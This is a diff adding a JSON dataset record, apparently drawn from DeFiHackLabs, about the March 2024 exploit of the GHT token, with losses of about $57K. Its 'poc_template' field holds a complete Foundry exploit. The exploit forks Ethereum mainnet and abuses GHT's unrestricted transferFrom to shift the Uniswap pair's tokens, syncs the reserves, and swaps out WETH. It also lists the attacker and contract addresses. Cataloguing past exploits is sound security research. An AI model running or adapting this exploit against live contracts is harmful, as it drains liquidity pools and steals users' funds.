@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20240301_ght",
+  "slug": "ght_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "GHT",
+  "attack_date": "2024-03-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "GHT - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~$57K\n// Attacker : https://etherscan.io/address/0x096f0f03e4be68d7e6dd39b22a3846b8ce9849a3\n// Attack Contract : https://etherscan.io/address/0xcc5159b5538268f45afda7b5756fa8769ce3e21f\n// Vuln Contract : https://etherscan.io/address/0x528e046acfb52bd3f9c400e7a5c79a8a2c2863d0\n// Attack Tx : https://app.blocksec.com/explorer/tx/eth/0xd17266bcdf30cbcbd7d0b5a006f43141981aeee2e1f860f68c9a1805ecacbc68?line=3\ninterface IGHT {\n    function transferFrom(address, address, uint256) external;\n    function balanceOf(\n        address\n    ) external view returns (uint256);\n}\n\ninterface CheatCodesNew {\n    /// Creates and also selects new fork with the given endpoint and at the block the given transaction was mined in,\n    /// replays all transaction mined in the block before the transaction, returns the identifier of the fork.\n    function createSelectFork(string calldata urlOrAlias, bytes32 txHash) external returns (uint256 forkId);\n}\n\ncontract ContractTest is Test {\n    WETH9 private constant WETH = WETH9(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2);\n    IGHT private constant GHT = IGHT(0x528e046ACfb52bD3f9c400e7A5c79A8a2c2863d0);\n    Uni_Pair_V2 private constant WETH_GHT = Uni_Pair_V2(0x706206EabD6A70ca4992eEc1646B6D1599259CAe);\n\n    function setUp() public {\n        CheatCodesNew(address(vm)).createSelectFork(\n            \"mainnet\", bytes32(0xd17266bcdf30cbcbd7d0b5a006f43141981aeee2e1f860f68c9a1805ecacbc68)\n        );\n        vm.label(address(WETH), \"WETH\");\n        vm.label(address(GHT), \"GHT\");\n        vm.label(address(WETH_GHT), \"WETH_GHT\");\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\n            \"Exploiter WETH balance before attack\", WETH.balanceOf(address(this)), WETH.decimals()\n        );\n        uint256 amount = GHT.balanceOf(address(WETH_GHT));\n        GHT.transferFrom(address(WETH_GHT), address(GHT), amount - 1);\n        WETH_GHT.sync();\n        amount = GHT.balanceOf(address(GHT));\n        GHT.transferFrom(address(GHT), address(WETH_GHT), amount);\n        uint256 balance = GHT.balanceOf(address(WETH_GHT));\n        (uint256 reserveIn, uint256 reserveOut,) = WETH_GHT.getReserves();\n        uint256 amountIn = balance - reserveIn;\n        uint256 amountInWithFee = amountIn * 997;\n        uint256 numerator = amountInWithFee * reserveOut;\n        uint256 denominator = reserveIn * 1000 + amountInWithFee;\n        uint256 amountOut = numerator / denominator;\n\n        WETH_GHT.swap(0, amountOut, address(this), \"\");\n        emit log_named_decimal_uint(\n            \"Exploiter WETH balance after attack\", WETH.balanceOf(address(this)), WETH.decimals()\n        );\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2024-03/GHT_exp.sol",
+    "is_unlisted": true
+  }
+}
